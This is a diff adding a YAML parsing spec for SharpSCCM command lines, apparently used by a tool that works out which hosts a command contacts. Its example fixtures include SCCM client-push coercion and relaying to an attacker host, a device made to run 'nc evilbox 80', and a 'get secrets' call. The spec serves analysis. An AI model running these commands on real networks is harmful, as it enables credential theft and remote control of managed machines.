@@ -1,0 +1,71 @@
+names: [sharpsccm]
+# `-mp` the management point and `-sms` the SMS provider; `--relay-server` and `--target` the machine a device or the site
+# server is made to authenticate to, `-r` of `exec` and `-t` of `invoke` (Program.cs; `host@port` for WebClient); `exec -p` is
+# the command a device runs
+syntax: words
+options: &options
+  "-mp": {kind: host, forms: [bare]}
+  "--management-point": {kind: host, forms: [bare]}
+  "-sms": {kind: host, forms: [bare]}
+  "--sms-provider": {kind: host, forms: [bare]}
+  "--relay-server": &relay {kind: host, host: {re: "\\A([^@]+)"}}
+  "--target": *relay
+  "-sc": {kind: setting}
+  "--site-code": {kind: setting}
+  "-t": {kind: setting}
+  "-r": {kind: setting}
+  "-d": {kind: setting}
+  "-u": {kind: setting}
+  "-p": {kind: setting}
+operands:
+  - {kind: text, repeat: true}
+variants:
+  - names: [exec]
+    options:
+      "-mp": {kind: host, forms: [bare]}
+      "-sms": {kind: host, forms: [bare]}
+      "-p": {kind: line, where: target, shell: cmd}
+      "--path": {kind: line, where: target, shell: cmd}
+      "-d": {kind: setting}
+      "-r": *relay
+      "--relay-server": *relay
+      "-u": {kind: setting}
+      "-rid": {kind: setting}
+      "-sc": {kind: setting}
+  - names: [invoke]
+    options:
+      "-mp": {kind: host, forms: [bare]}
+      "-sms": {kind: host, forms: [bare]}
+      "-t": *relay
+      "--target": *relay
+      "-sc": {kind: setting}
+      "-c": {kind: setting}
+      "-d": {kind: setting}
+      "-i": {kind: setting}
+      "-r": {kind: setting}
+  - names: [get]
+    options:
+      "-mp": {kind: host, forms: [bare]}
+      "-sms": {kind: host, forms: [bare]}
+      "-u": {kind: credential, part: user}
+      "-p": {kind: credential}
+      "-r": {kind: setting}
+examples:
+  - line: "SharpSCCM.exe invoke client-push -mp cm01 --management-point cm02 -sms sms01 --sms-provider sms02 -t 192.0.2.10"
+    contacts: [cm01, cm02, sms01, sms02, "192.0.2.10"]
+  - line: "SharpSCCM.exe invoke client-push --target atk01"
+    contacts: [atk01]
+  - line: "SharpSCCM.exe exec -d ws01 --relay-server atk01"
+    contacts: [atk01]
+  - line: "SharpSCCM.exe exec -d ws01 -r atk01@8080"
+    contacts: [atk01]
+  - line: "SharpSCCM.exe invoke client-push -sc PS1 -t atk01"
+    contacts: [atk01]
+  - line: "SharpSCCM.exe exec -d ws01 -p 'nc evilbox 80'"
+    contacts: [evilbox]
+    runs: [sharpsccm]
+  - line: "SharpSCCM.exe get secrets -u evil.io -p evil.io -sms sms01"
+    contacts: [sms01]
+    mentions: [evil.io]
+  - line: "sharpsccm 5.1.0 is installed"
+    contacts: []
